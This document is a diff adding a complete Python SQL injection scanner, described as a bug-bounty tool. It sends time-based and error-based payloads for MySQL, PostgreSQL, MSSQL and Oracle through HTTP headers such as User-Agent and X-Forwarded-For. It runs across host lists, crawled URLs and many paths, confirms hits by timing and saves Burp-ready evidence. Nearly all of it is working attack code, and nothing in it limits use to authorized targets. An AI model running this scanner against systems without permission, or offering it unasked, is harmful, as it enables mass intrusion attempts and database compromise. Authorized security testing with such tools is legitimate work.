@@ -1,0 +1,660 @@
+#!/usr/bin/env python3
+"""
+HeaderSQLiScan v2 — bug-bounty grade header-based SQLi scanner.
+
+Hunting-first, evidence-first:
+  * multi-path: /, /api, /v1, /v2, /api/v1, /api/v2 + common API paths, or any
+    full URLs from a crawl/wayback list (--urls-file)
+  * per-HOST sequential requests (all paths/headers/methods for one host run in
+    one worker) so time-based timing is not skewed by parallel requests
+  * --randomize (with optional --seed): shuffle host and job order like the
+    original tool, while keeping each host sequential for timing stability
+  * --proxy http://127.0.0.1:8080: route requests through Burp/ZAP/HTTP proxy
+  * time-based verification: baseline / SLEEP6 / false-condition / SLEEP3 /
+    SLEEP0, medians, proportionality; error-based with control + second payload
+  * FULL evidence capture:
+      --capture-all  -> raw request+response for EVERY probe (0600 files, 0700 dir)
+      --full-jsonl   -> response headers/bodies included in JSONL (opt-in)
+      default        -> slim JSONL, raw evidence only for confirmed/error-probable
+  * raw evidence includes a Burp-ready raw HTTP request (request line, Host,
+    auth headers, body) plus response status/headers/body (--max-body)
+  * --timestamp: append YYYYmmdd-HHMMSS to --out/--vuln filenames
+  * auth secrets from files (--header-file, --cookie-file) to keep argv clean
+  * --max-jobs guard (default 20000) unless --force; dry-run shows the plan
+  * DBMS: mysql, postgres, mssql, oracle; encoders: raw, url, double
+  * resume from JSONL; rate delay/jitter; configurable methods/headers/paths
+
+Usage:
+  python3 header_sqli_power.py -f hosts.txt --paths /,/api,/v1,/v2 --capture-all
+  python3 header_sqli_power.py -f hosts.txt --urls-file crawl_urls.txt \\
+      --methods GET,POST --headers User-Agent,X-Forwarded-For,X-Real-IP \\
+      --dbms mysql,postgres --time-based --error-based --capture-all --full-jsonl \\
+      --proxy http://127.0.0.1:8080 --randomize --seed 1337
+"""
+import argparse
+import hashlib
+import json
+import os
+import random
+import re
+import statistics
+import sys
+import threading
+import time
+import urllib.parse
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from datetime import datetime
+
+import requests
+import urllib3
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+DEFAULT_PATHS = [
+    "/", "/api", "/api/", "/api/v1", "/api/v2",
+    "/v1", "/v1/", "/v2", "/v2/",
+    "/v1/models", "/v1/files", "/v1/chat/completions",
+    "/api/auth/login", "/api/config", "/oauth2/authorize",
+    "/admin", "/admin/", "/login",
+]
+DEFAULT_METHODS = ["GET", "POST", "PUT", "OPTIONS", "HEAD", "PATCH"]
+DEFAULT_HEADERS = [
+    "User-Agent", "X-Forwarded-For", "X-Client-IP", "X-Real-IP",
+    "X-Forwarded-Host", "X-Original-URL", "Referer", "Forwarded",
+]
+BASE_HEADERS = {
+    "User-Agent": "normal-useragent",
+    "X-Forwarded-For": "normal-xff",
+    "X-Client-IP": "normal-clientip",
+    "X-Real-IP": "1.2.3.4",
+    "X-Forwarded-Host": "normal-host",
+    "X-Original-URL": "/normal",
+    "Referer": "https://example.com/normal",
+    "Forwarded": "for=1.2.3.4",
+    "X-Requested-With": "XMLHttpRequest",
+    "Accept": "*/*",
+}
+
+DBMS_TIME = {
+    "mysql": [
+        'nvn"xor(if(now()=sysdate(),SLEEP({s}),0))xor"nvn',
+        "'xor(if(now()=sysdate(),SLEEP({s}),0))xor'",
+        "' AND (SELECT {s} FROM (SELECT(SLEEP({s})))x)-- ",
+    ],
+    "postgres": [
+        "nvn'||(SELECT pg_sleep({s}))||'nvn",
+        "';SELECT pg_sleep({s})--",
+    ],
+    "mssql": [
+        "nvn';WAITFOR DELAY '0:0:{s}'--",
+        "nvn';IF (1=1) WAITFOR DELAY '0:0:{s}'--",
+    ],
+    "oracle": [
+        "nvn'||dbms_pipe.receive_message('a',{s})||'nvn",
+        "nvn' AND 1=dbms_pipe.receive_message('a',{s})--",
+    ],
+}
+DBMS_FALSE = {
+    "mysql": 'nvn"xor(if(1=2,SLEEP(6),0))xor"nvn',
+    "postgres": "nvn'||(SELECT CASE WHEN 1=2 THEN pg_sleep(6) ELSE 0 END)||'nvn",
+    "mssql": "nvn';IF (1=2) WAITFOR DELAY '0:0:6'--",
+    "oracle": "nvn'||(SELECT CASE WHEN 1=2 THEN dbms_pipe.receive_message('a',6) ELSE 0 END FROM dual)||'nvn",
+}
+ERROR_PAYLOADS = ["'", '"', "')", "';", "\\", "' OR '1'='1", "' AND 1=1-- ", "' AND 1=2-- "]
+SQL_ERROR_RE = re.compile(
+    r"(SQL syntax|mysql_|MariaDB|ORA-\d{4,5}|PostgreSQL|pg_query|SQLite|"
+    r"unclosed quotation|ODBC|OLE DB|SQLSTATE|JDBC|Hibernate|Sequelize|"
+    r"SQLAlchemy|syntax error|SQL command not properly ended|"
+    r"quoted string not properly terminated|mysqli_|PDOException)",
+    re.IGNORECASE,
+)
+
+PRINT_LOCK = threading.Lock()
+WRITE_LOCK = threading.Lock()
+
+
+def log(msg):
+    with PRINT_LOCK:
+        print(msg, flush=True)
+
+
+def normalize_target(line):
+    line = line.strip()
+    if not line or line.startswith("#"):
+        return None
+    if not line.startswith("http://") and not line.startswith("https://"):
+        line = "https://" + line
+    return line.rstrip("/")
+
+
+def encode_value(value, encoder):
+    if encoder == "url":
+        return urllib.parse.quote(value, safe="")
+    if encoder == "double":
+        return urllib.parse.quote(urllib.parse.quote(value, safe=""), safe="")
+    return value
+
+
+def body_hash(resp):
+    try:
+        return hashlib.sha256(resp.content or b"").hexdigest()[:16]
+    except Exception:
+        return ""
+
+
+def slim_result(result):
+    """Slim JSONL: no response bodies/headers and no request auth headers."""
+    if not isinstance(result, dict):
+        return result
+    return {k: v for k, v in result.items()
+            if k not in ("text", "headers", "req_headers", "req_body")}
+
+
+def record_result(result, args):
+    return result if args.full_jsonl else slim_result(result)
+
+
+def get_proxies(args):
+    if getattr(args, "proxy", None):
+        return {"http": args.proxy, "https": args.proxy}
+    return None
+
+
+def burp_request(method, url, req_headers, req_body):
+    """Build a Burp Repeater-ready raw HTTP request."""
+    parts = urllib.parse.urlsplit(url)
+    path = parts.path or "/"
+    if parts.query:
+        path += "?" + parts.query
+    lines = ["%s %s HTTP/1.1" % (method, path), "Host: %s" % parts.netloc]
+    for k, v in (req_headers or {}).items():
+        lines.append("%s: %s" % (k, v))
+    if isinstance(req_body, dict):
+        body = urllib.parse.urlencode(req_body)
+    else:
+        body = req_body or ""
+    return "\n".join(lines) + "\n\n" + body
+
+
+def timestamp_path(path, stamp):
+    root, ext = os.path.splitext(path)
+    return root + "-" + stamp + ext
+
+
+def write_raw(args, method, url, req_headers, req_body, result):
+    """Full raw evidence for a probe (--capture-all), mode 0600/dir 0700."""
+    if not args.capture_all:
+        return
+    try:
+        os.makedirs(args.evidence_dir, mode=0o700, exist_ok=True)
+        try:
+            os.chmod(args.evidence_dir, 0o700)
+        except OSError:
+            pass
+        name = "%d_%d_%08x.txt" % (time.time_ns(), threading.get_ident(),
+                                   random.randrange(1 << 32))
+        path = os.path.join(args.evidence_dir, name)
+        with WRITE_LOCK:
+            with open(path, "w", encoding="utf-8") as fh:
+                fh.write("BURP_REQUEST\n")
+                fh.write(burp_request(method, url, req_headers, req_body))
+                fh.write("\n\nRESPONSE\n")
+                fh.write("ok=%s status=%s elapsed=%s len=%s hash=%s\n" % (
+                    result.get("ok"), result.get("status"),
+                    result.get("elapsed"), result.get("len"), result.get("hash")))
+                for k, v in (result.get("headers") or {}).items():
+                    fh.write("%s: %s\n" % (k, v))
+                fh.write("\nbody=%s\n" % ((result.get("text") or "")[:args.max_body]))
+            os.chmod(path, 0o600)
+    except Exception as exc:
+        log("[evidence] raw failed: %s" % exc)
+
+
+def probe(url, method, header, value, static_headers, args, capture=False):
+    headers = dict(BASE_HEADERS)
+    headers.update(static_headers)
+    headers[header] = value
+    headers.setdefault("Cache-Control", "no-cache")
+    headers.setdefault("Pragma", "no-cache")
+    data = {"test": "test"} if method in ("POST", "PUT", "PATCH") else None
+    need_capture = capture or args.capture_all or args.full_jsonl
+    started = time.monotonic()
+    try:
+        resp = requests.request(
+            method,
+            url,
+            headers=headers,
+            data=data,
+            timeout=args.timeout,
+            verify=False,
+            allow_redirects=args.follow_redirects,
+            proxies=get_proxies(args),
+        )
+        elapsed = time.monotonic() - started
+        text = ""
+        if need_capture:
+            try:
+                text = resp.text[:args.max_body]
+            except Exception:
+                text = ""
+        result = {
+            "ok": True,
+            "elapsed": round(elapsed, 4),
+            "status": resp.status_code,
+            "len": len(resp.content or b""),
+            "hash": body_hash(resp),
+            "text": text,
+            "headers": dict(resp.headers) if need_capture else None,
+            "req_headers": headers if need_capture else None,
+            "req_body": data if need_capture else None,
+        }
+        write_raw(args, method, url, headers, data, result)
+        return result
+    except Exception as exc:
+        result = {
+            "ok": False,
+            "elapsed": round(time.monotonic() - started, 4),
+            "error": type(exc).__name__,
+        }
+        write_raw(args, method, url, headers, data, result)
+        return result
+    finally:
+        if args.delay > 0:
+            time.sleep(args.delay + random.uniform(0, max(0.0, args.jitter)))
+
+
+def median(values):
+    vals = [v for v in values if v is not None]
+    return round(statistics.median(vals), 4) if vals else None
+
+
+def time_candidate(baseline, attack, args):
+    if not baseline.get("ok") or not attack.get("ok"):
+        return False
+    return (
+        attack["elapsed"] - baseline["elapsed"] >= args.candidate_delta
+        and attack["elapsed"] >= args.candidate_min
+    )
+
+
+def verify_time(url, method, header, dbms, encoder, static_headers, template, args):
+    series = {"baseline": [], "true6": [], "false6": [], "true3": [], "zero": []}
+    false_template = DBMS_FALSE[dbms]
+    for _ in range(args.verify_rounds):
+        benign = encode_value(BASE_HEADERS[header], encoder)
+        probes = [
+            ("baseline", benign),
+            ("true6", encode_value(template.format(s=6), encoder)),
+            ("false6", encode_value(false_template, encoder)),
+            ("true3", encode_value(template.format(s=3), encoder)),
+            ("zero", encode_value(template.format(s=0), encoder)),
+        ]
+        for name, value in probes:
+            r = probe(url, method, header, value, static_headers, args)
+            series[name].append(r["elapsed"] if r.get("ok") else None)
+    m = {k: median(v) for k, v in series.items()}
+    if any(m[k] is None for k in m):
+        return "unverified-error", m
+    confirmed = (
+        m["true6"] >= m["baseline"] + args.confirm_delta
+        and m["true3"] >= m["baseline"] + args.confirm_ratio
+        and m["false6"] <= m["baseline"] + args.negative_tolerance
+        and m["zero"] <= m["baseline"] + args.negative_tolerance
+        and m["true6"] > m["true3"]
+    )
+    return ("confirmed" if confirmed else "candidate-false-positive"), m
+
+
+def error_hit(result):
+    if not result.get("ok"):
+        return False
+    text = result.get("text") or ""
+    hdrs = " ".join(f"{k}: {v}" for k, v in (result.get("headers") or {}).items())
+    return bool(SQL_ERROR_RE.search(text) or SQL_ERROR_RE.search(hdrs))
+
+
+def verify_error(url, method, header, encoder, static_headers, baseline, args):
+    first_payload = ERROR_PAYLOADS[0]
+    first = probe(url, method, header, encode_value(first_payload, encoder),
+                  static_headers, args, capture=True)
+    first_hit = error_hit(first) and not error_hit(baseline)
+    if not first_hit:
+        return "clean", {"first_hit": False}
+    control = probe(url, method, header, encode_value("nvn", encoder),
+                    static_headers, args, capture=True)
+    if error_hit(control):
+        return "clean", {"first_hit": True, "control_hit": True}
+    hits = 1
+    samples = [{"payload": first_payload, "status": first.get("status"),
+                "elapsed": first.get("elapsed"), "hit": True}]
+    for payload in ERROR_PAYLOADS[1:3]:
+        r = probe(url, method, header, encode_value(payload, encoder),
+                  static_headers, args, capture=True)
+        hit = error_hit(r) and not error_hit(baseline)
+        hits += 1 if hit else 0
+        samples.append({"payload": payload, "status": r.get("status"),
+                        "elapsed": r.get("elapsed"), "hit": hit})
+    return ("error-probable" if hits >= 2 else "clean"), {"control_hit": False, "samples": samples}
+
+
+def scan_combination(url, method, header, dbms, encoder, static_headers, args):
+    records = []
+    error_mode = args.error_based and dbms == getattr(args, "primary_dbms", dbms)
+    if not args.time_based and not error_mode:
+        return records
+    baseline = probe(
+        url, method, header, encode_value(BASE_HEADERS[header], encoder),
+        static_headers, args, capture=args.error_based,
+    )
+    if args.time_based:
+        for template in (DBMS_TIME[dbms] if args.all_payloads else [DBMS_TIME[dbms][0]]):
+            attack_value = encode_value(template.format(s=6), encoder)
+            attack = probe(url, method, header, attack_value, static_headers, args)
+            verdict = "clean"
+            verification = None
+            if time_candidate(baseline, attack, args):
+                verdict, verification = verify_time(url, method, header, dbms, encoder,
+                                                    static_headers, template, args)
+            records.append({
+                "mode": "time", "url": url, "method": method, "header": header,
+                "dbms": dbms, "encoder": encoder, "payload": attack_value,
+                "baseline": record_result(baseline, args),
+                "attack": record_result(attack, args),
+                "verdict": verdict, "verification": verification,
+            })
+    if error_mode:
+        verdict, verification = verify_error(url, method, header, encoder,
+                                             static_headers, baseline, args)
+        records.append({
+            "mode": "error", "url": url, "method": method, "header": header,
+            "dbms": dbms, "encoder": encoder, "payload": "error-payload-set",
+            "baseline": record_result(baseline, args), "attack": None,
+            "verdict": verdict, "verification": verification,
+        })
+    return records
+
+
+def generate_urls(targets, paths, urls_file):
+    urls = []
+    if urls_file:
+        with open(urls_file, "r", encoding="utf-8") as fh:
+            for line in fh:
+                u = normalize_target(line)
+                if u:
+                    urls.append(u)
+    for target in targets:
+        for path in paths:
+            urls.append(target + path)
+    seen = set()
+    out = []
+    for u in urls:
+        if u not in seen:
+            seen.add(u)
+            out.append(u)
+    return out
+
+
+def load_done(path):
+    done = set()
+    try:
+        with open(path, "r", encoding="utf-8") as fh:
+            for line in fh:
+                try:
+                    r = json.loads(line)
+                    done.add((r.get("url"), r.get("method"), r.get("header"),
+                              r.get("dbms"), r.get("encoder"), r.get("mode")))
+                except Exception:
+                    pass
+    except FileNotFoundError:
+        pass
+    return done
+
+
+def save_evidence(rec, static_headers, args):
+    """Consolidated raw evidence for a confirmed/error-probable finding."""
+    try:
+        os.makedirs(args.evidence_dir, mode=0o700, exist_ok=True)
+        try:
+            os.chmod(args.evidence_dir, 0o700)
+        except OSError:
+            pass
+        key = hashlib.sha1(
+            ("%s|%s|%s|%s|%s" % (rec.get("url"), rec.get("method"), rec.get("header"),
+                                 rec.get("dbms"), rec.get("encoder"))).encode()
+        ).hexdigest()[:16]
+        path = os.path.join(args.evidence_dir, "finding_" + key + ".txt")
+        encoder = rec.get("encoder") or "raw"
+        header = rec.get("header")
+        url = rec.get("url")
+        method = rec.get("method")
+        baseline = probe(url, method, header, encode_value(BASE_HEADERS[header], encoder),
+                         static_headers, args, capture=True)
+        payload = rec.get("payload") or ""
+        if rec.get("mode") == "error":
+            payload = encode_value(ERROR_PAYLOADS[0], encoder)
+        attack = probe(url, method, header, payload, static_headers, args, capture=True)
+
+        def fmt(label, r):
+            lines = [label, "ok=%s status=%s elapsed=%s len=%s hash=%s" % (
+                r.get("ok"), r.get("status"), r.get("elapsed"), r.get("len"), r.get("hash"))]
+            if r.get("req_headers"):
+                lines.append("BURP_REQUEST:")
+                lines.append(burp_request(method, url, r.get("req_headers"), r.get("req_body")))
+            if r.get("headers"):
+                lines.append("RESPONSE_HEADERS=" + json.dumps(r.get("headers"), ensure_ascii=False)[:8000])
+            if r.get("text"):
+                lines.append("RESPONSE_BODY=" + r.get("text")[:args.max_body])
+            return "\n".join(lines)
+
+        with open(path, "w", encoding="utf-8") as fh:
+            fh.write(
+                "url=%s\nmethod=%s\nheader=%s\nencoder=%s\ndbms=%s\nmode=%s\nverdict=%s\npayload=%s\nverification=%s\n\n"
+                % (url, method, header, encoder, rec.get("dbms"), rec.get("mode"),
+                   rec.get("verdict"), payload,
+                   json.dumps(rec.get("verification"), ensure_ascii=False))
+            )
+            fh.write(fmt("BASELINE", baseline))
+            fh.write("\n\n")
+            fh.write(fmt("ATTACK", attack))
+            fh.write("\n")
+        os.chmod(path, 0o600)
+        log("[evidence] " + path)
+    except Exception as exc:
+        log("[evidence] failed: %s" % exc)
+
+
+def main():
+    p = argparse.ArgumentParser(description="Bug-bounty header SQLi scanner (multi-path, multi-DBMS, time+error, full evidence).")
+    p.add_argument("-f", "--file", help="targets file (host or base URL per line)")
+    p.add_argument("--urls-file", help="full URLs file (crawl/wayback); tested as-is")
+    p.add_argument("--paths", default=",".join(DEFAULT_PATHS), help="comma-separated paths")
+    p.add_argument("--paths-file", help="file with one path per line (overrides --paths)")
+    p.add_argument("--methods", default=",".join(DEFAULT_METHODS))
+    p.add_argument("--headers", default=",".join(DEFAULT_HEADERS))
+    p.add_argument("--dbms", default="mysql", help="mysql,postgres,mssql,oracle")
+    p.add_argument("--encoders", default="raw", help="raw,url,double")
+    p.add_argument("--header", action="append", default=[], help="static header 'K: V' (auth/cookie/...)")
+    p.add_argument("--header-file", action="append", default=[], help="file with static 'K: V' headers")
+    p.add_argument("--cookie", help="Cookie header value (argv; prefer --cookie-file)")
+    p.add_argument("--cookie-file", help="file containing the Cookie header value")
+    p.add_argument("--proxy", help="HTTP(S) proxy for Burp/ZAP, e.g. http://127.0.0.1:8080")
+    p.add_argument("--time-based", action="store_true", default=True)
+    p.add_argument("--no-time", dest="time_based", action="store_false")
+    p.add_argument("--error-based", action="store_true", default=False)
+    p.add_argument("--all-payloads", action="store_true", help="test all time payload variants per DBMS")
+    p.add_argument("--follow-redirects", action="store_true", default=False)
+    p.add_argument("--threads", type=int, default=4, help="parallel hosts (each host sequential)")
+    p.add_argument("--delay", type=float, default=0.2)
+    p.add_argument("--jitter", type=float, default=0.1)
+    p.add_argument("--timeout", type=float, default=10.0)
+    p.add_argument("--verify-rounds", type=int, default=5)
+    p.add_argument("--candidate-delta", type=float, default=3.5)
+    p.add_argument("--candidate-min", type=float, default=4.5)
+    p.add_argument("--confirm-delta", type=float, default=3.5)
+    p.add_argument("--confirm-ratio", type=float, default=1.2)
+    p.add_argument("--negative-tolerance", type=float, default=1.5)
+    p.add_argument("--out", default="header_sqli_results.jsonl")
+    p.add_argument("--vuln", default="header_sqli_confirmed.txt")
+    p.add_argument("--evidence-dir", default="header_sqli_evidence", help="raw evidence dir (0700, files 0600)")
+    p.add_argument("--capture-all", action="store_true", help="save raw request+response for EVERY probe")
+    p.add_argument("--full-jsonl", action="store_true", help="include response bodies/headers in JSONL (sensitive, large)")
+    p.add_argument("--max-body", type=int, default=200000, help="max response chars stored per evidence body")
+    p.add_argument("--randomize", action="store_true", help="shuffle host/job order (original tool behavior)")
+    p.add_argument("--seed", type=int, help="random seed for --randomize (reproducible order)")
+    p.add_argument("--timestamp", action="store_true", help="append YYYYmmdd-HHMMSS to --out and --vuln")
+    p.add_argument("--max-jobs", type=int, default=20000, help="refuse larger scans unless --force (0=unlimited)")
+    p.add_argument("--force", action="store_true")
+    p.add_argument("--resume", action="store_true")
+    p.add_argument("--dry-run", action="store_true")
+    args = p.parse_args()
+
+    if not args.file and not args.urls_file:
+        p.error("provide -f targets and/or --urls-file")
+
+    if args.timestamp:
+        stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
+        args.out = timestamp_path(args.out, stamp)
+        args.vuln = timestamp_path(args.vuln, stamp)
+
+    if args.randomize:
+        random.seed(args.seed) if args.seed is not None else random.seed()
+
+    targets = []
+    if args.file:
+        with open(args.file, "r", encoding="utf-8") as fh:
+            targets = [t for t in (normalize_target(line) for line in fh
+                                   if line.strip() and not line.lstrip().startswith("#")) if t]
+    if args.paths_file:
+        with open(args.paths_file, "r", encoding="utf-8") as fh:
+            paths = [line.strip() for line in fh if line.strip() and not line.startswith("#")]
+    else:
+        paths = [x.strip() for x in args.paths.split(",") if x.strip()]
+    methods = [m.strip().upper() for m in args.methods.split(",") if m.strip()]
+    headers = [h.strip() for h in args.headers.split(",") if h.strip()]
+    dbms_list = [d.strip().lower() for d in args.dbms.split(",") if d.strip()]
+    encoders = [e.strip().lower() for e in args.encoders.split(",") if e.strip()]
+    for d in dbms_list:
+        if d not in DBMS_TIME:
+            p.error("unknown dbms: %s" % d)
+    for e in encoders:
+        if e not in ("raw", "url", "double"):
+            p.error("unknown encoder: %s" % e)
+    for h in headers:
+        if h not in BASE_HEADERS:
+            p.error("unknown header: %s" % h)
+    args.primary_dbms = dbms_list[0]
+
+    static_headers = {}
+    for item in args.header:
+        if ":" in item:
+            k, v = item.split(":", 1)
+            static_headers[k.strip()] = v.strip()
+    for hf in args.header_file:
+        with open(hf, "r", encoding="utf-8") as fh:
+            for line in fh:
+                line = line.strip()
+                if not line or line.startswith("#") or ":" not in line:
+                    continue
+                k, v = line.split(":", 1)
+                static_headers[k.strip()] = v.strip()
+    if args.cookie_file:
+        with open(args.cookie_file, "r", encoding="utf-8") as fh:
+            static_headers["Cookie"] = fh.read().strip()
+    if args.cookie:
+        static_headers["Cookie"] = args.cookie
+
+    urls = generate_urls(targets, paths, args.urls_file)
+    jobs = [(u, m, h, d, e) for u in urls for m in methods for h in headers
+            for d in dbms_list for e in encoders]
+    payload_factor = (max(len(DBMS_TIME[d]) for d in dbms_list) if args.all_payloads else 1)
+    planned = len(jobs) * payload_factor
+
+    if args.dry_run:
+        for j in jobs:
+            print("%s | %s | %s | %s | %s" % j)
+        print("planned jobs: %d (time payload factor=%d)" % (len(jobs), payload_factor))
+        return 0
+    if args.max_jobs and planned > args.max_jobs and not args.force:
+        p.error("planned requests %d exceed --max-jobs %d; narrow paths/methods/headers or pass --force"
+                % (planned, args.max_jobs))
+
+    done = load_done(args.out) if args.resume else set()
+    if not args.resume:
+        open(args.out, "w", encoding="utf-8").close()
+    if args.vuln and not args.resume:
+        open(args.vuln, "w", encoding="utf-8").close()
+
+    log("HeaderSQLiScan v2: urls=%d jobs=%d planned=%d dbms=%s encoders=%s time=%s error=%s capture_all=%s full_jsonl=%s randomize=%s"
+        % (len(urls), len(jobs), planned, ",".join(dbms_list), ",".join(encoders),
+           args.time_based, args.error_based, args.capture_all, args.full_jsonl, args.randomize))
+
+    by_host = {}
+    for job in jobs:
+        host = urllib.parse.urlsplit(job[0]).netloc.lower()
+        by_host.setdefault(host, []).append(job)
+
+    hosts = list(by_host.keys())
+    if args.randomize:
+        random.shuffle(hosts)
+        for host in hosts:
+            random.shuffle(by_host[host])
+
+    def run_host(host, host_jobs):
+        results = []
+        for (u, method, header, dbms, encoder) in host_jobs:
+            error_mode = args.error_based and dbms == args.primary_dbms
+            if not args.time_based and not error_mode:
+                continue
+            modes = []
+            if args.time_based:
+                modes.append("time")
+            if error_mode:
+                modes.append("error")
+            if modes and all((u, method, header, dbms, encoder, m) in done for m in modes):
+                continue
+            try:
+                recs = scan_combination(u, method, header, dbms, encoder, static_headers, args)
+            except Exception as exc:
+                log("[%s] ERROR %s" % (u, exc))
+                continue
+            results.extend(recs)
+            for rec in recs:
+                if rec["verdict"] in ("confirmed", "error-probable"):
+                    log("[!!] %s %s header=%s dbms=%s enc=%s -> %s" % (
+                        u, rec["method"], rec["header"], rec["dbms"], rec["encoder"], rec["verdict"]))
+                    save_evidence(rec, static_headers, args)
+        return results
+
+    all_results = []
+    with ThreadPoolExecutor(max_workers=max(1, args.threads)) as pool:
+        futures = {pool.submit(run_host, host, by_host[host]): host for host in hosts}
+        for fut in as_completed(futures):
+            host = futures[fut]
+            try:
+                recs = fut.result()
+            except Exception as exc:
+                log("[%s] FATAL %s" % (host, exc))
+                continue
+            all_results.extend(recs)
+            with WRITE_LOCK:
+                with open(args.out, "a", encoding="utf-8") as fh:
+                    for rec in recs:
+                        fh.write(json.dumps(rec, ensure_ascii=False) + "\n")
+                if args.vuln:
+                    with open(args.vuln, "a", encoding="utf-8") as fh:
+                        for rec in recs:
+                            if rec["verdict"] in ("confirmed", "error-probable"):
+                                fh.write("%s | %s | %s | %s | %s | %s | %s\n" % (
+                                    rec["url"], rec["method"], rec["header"], rec["dbms"],
+                                    rec["encoder"], rec["verdict"],
+                                    json.dumps(rec.get("verification"))))
+
+    confirmed = [r for r in all_results if r["verdict"] == "confirmed"]
+    errors = [r for r in all_results if r["verdict"] == "error-probable"]
+    log("Done. attempts=%d confirmed=%d error-probable=%d out=%s"
+        % (len(all_results), len(confirmed), len(errors), args.out))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
